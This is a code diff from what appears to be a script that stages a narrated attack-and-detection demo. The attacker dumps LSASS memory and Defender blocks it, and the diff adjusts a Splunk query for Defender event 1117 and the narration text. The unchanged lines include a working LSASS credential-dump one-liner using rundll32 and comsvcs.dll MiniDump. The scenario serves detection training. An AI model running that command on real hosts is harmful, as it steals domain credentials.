@@ -182,8 +182,8 @@ def s03_memory():
     b = red("The fast way", "He needs a name the domain knows. Names are kept in one process: LSASS.")
     b += rdp(["cls", "$p=(Get-Process lsass).Id"], hold=2) + by_hand("T1003.001-2")
     b += rdp(["rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump $p C:\\Windows\\Temp\\lsass.dmp full"], hold=9)
-    b += expect("index=defender host=FS01 \"lsass.dmp\" \"Quarantine\" _time>={t0}", 240)
-    b += red("The guard was awake", "The dump was written. Then the antivirus took it out of his hands.", status="BLOCKED")
+    b += expect("index=defender host=FS01 \"lsass.dmp\" \"<EventID>1117\" _time>={t0}", 240)
+    b += red("The guard was awake", "The antivirus knows this command. It stopped it: no dump, and no password.", status="BLOCKED")
     b += rdp(["cls", "Test-Path C:\\Windows\\Temp\\lsass.dmp",
               "Get-WinEvent -FilterHashtable @{LogName='Microsoft-Windows-Windows Defender/Operational';Id=1117} -MaxEvents 4 | "
               "% { $x=[xml]$_.ToXml(); $d=$x.Event.EventData.Data; '{0:HH:mm:ss}  {1}  {2}' -f $_.TimeCreated, "
